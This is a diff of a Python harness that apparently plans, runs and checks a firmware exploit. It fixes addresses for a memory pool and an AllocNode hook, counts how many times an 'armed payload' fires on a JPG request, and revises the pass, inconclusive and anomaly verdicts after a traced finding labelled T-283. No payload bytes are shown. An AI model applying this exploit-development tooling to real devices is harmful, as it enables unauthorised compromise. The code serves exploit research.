@@ -480,6 +480,12 @@ ZP_K1_POOL = (0x40E62C58, 0x40E631F8)
 ZP_K1_HEAD = 0x40E62C58
 ZP_JPG = 0x3801
 ZP_RES_BLOCKS = 0x1A0 // 16       # 26 request/output blocks
+# T-283 (the per-request count): ONE 0x1008 on a JPG reaches TWO k=1 AllocNode
+# invocations, not one -- the header read's open (0x402E9BF8 -> 0x401B8D08) and
+# the stat's open (0x402E9F4C -> 0x401B918C -> 0x40011BF0 -> posix_open at
+# 0x40011C28).  Both are sequential and each is closed before the next begins,
+# so the deterministic per-request count is 2; a stray client open makes it 3+.
+ZP_EXPECTED_N = 2
 
 
 def zp_image() -> list[int]:
@@ -3182,11 +3188,13 @@ def plan_zeropop(mode: int, arg0: int, arg1: int) -> int:
     _emit("CMD", OP_RDWR, [ZP_HOOK_OFF], "verify the restore")
     _emit("CMD", OP_CLOSE, [], "CloseSession")
     print("# pre-declared outcomes:")
-    print("#  PASS       : the payload ran once (counter seed+1, RES_STATE 1) and saved r1")
-    print("#               is a k1 pool node; the sweep's hard checks pass")
+    print("#  PASS       : the payload ran twice (counter seed+2 -- the deterministic")
+    print("#               JPG path, T-283: the read open + the stat open -- RES_STATE 1,")
+    print("#               saved r1 a k1 pool node; the sweep's hard checks pass")
     print("#  INCONCLUSIVE: no 0x3801 handle, the trigger did not open, or n=0; a pass is")
     print("#               not claimed and no retry is authorised")
-    print("#  INCONCLUSIVE_ATTRIBUTION: n>1 (a stray open fired the armed payload); the")
+    print("#  INCONCLUSIVE_ATTRIBUTION: n>2 (a stray open on top of the deterministic 2);")
+    print("#               the")
     print("#               capture may still be usable but the trigger is not attributed")
     print("#  ANOMALY    : the pre-state moved at the gadget fire, an entry-state surprise,")
     print("#               or the slot did not stay at the written target")
@@ -3386,26 +3394,37 @@ def go_zeropop_run(io, mode: int, arg0: int, arg1: int, emit=print) -> dict:
         sweep = memread_sweep(st, [list(b) for b in out2], n, mode, arg0, arg1)
         res["sweep"] = sweep
 
-        def add(name, ok, detail=""):
-            res["entry_checks"].append({"name": name, "ok": bool(ok), "detail": detail})
+        def add(name, ok, detail="", strict=True):
+            res["entry_checks"].append({"name": name, "ok": bool(ok), "detail": detail,
+                                        "strict": bool(strict)})
 
-        add("counter delta n == 1 (one payload invocation)", n == 1, f"n {n}")
+        add(f"counter delta n == {ZP_EXPECTED_N} (T-283: the read open + the stat open)",
+            n == ZP_EXPECTED_N, f"n {n}")
         add("saved r1 is a k=1 pool node",
             st is not None and ZP_K1_POOL[0] <= st[1] < ZP_K1_POOL[1],
             f"{st[1]:#010x}" if st is not None else "-")
-        add("saved r1 is the k=1 head node (LIFO)", st is not None and st[1] == ZP_K1_HEAD,
-            f"{st[1]:#010x}" if st is not None else "-")
+        # T-283 C4: informational only.  The live round measured saved r1 = node 1
+        # (0x40E62C70), i.e. exactly one k=1 node is held at steady state and the
+        # free head is node 1 -- the pool base is NOT the runtime head.  A future
+        # mode should compare against a P0 read of the 0x123A free head instead.
+        add("saved r1 is the live free head (informational; T-283: node 1, not the base)",
+            st is not None and st[1] == ZP_K1_HEAD + 0x18,
+            f"{st[1]:#010x}" if st is not None else "-", strict=False)
         add("saved r0 is a non-zero FS record", st is not None and st[0] != 0,
             f"{st[0]:#010x}" if st is not None else "-")
-        entry_bad = [c["name"] for c in res["entry_checks"] if not c["ok"]]
+        entry_bad = [c["name"] for c in res["entry_checks"]
+                     if not c["ok"] and c.get("strict", True)]
         if n == 0:
             res["verdict"] = "INCONCLUSIVE"
             res["reasons"].append("the payload did not run (counter still the seed)")
-        elif n != 1:
+        elif n != ZP_EXPECTED_N:
             res["verdict"] = "INCONCLUSIVE_ATTRIBUTION"
             res["reasons"].append(
-                f"the counter shows n={n}: a stray open fired the armed payload; the "
-                "capture may be usable but the trigger is not attributed")
+                f"the counter shows n={n}: the deterministic JPG path is "
+                f"{ZP_EXPECTED_N} invocations (the read open and the stat open, "
+                "T-283), so a different count means a stray open fired the armed "
+                "payload; the capture may be usable but the trigger is not "
+                "attributed")
         elif entry_bad:
             res["verdict"] = "ANOMALY"
             res["reasons"].append("entry-state surprise: " + "; ".join(entry_bad))
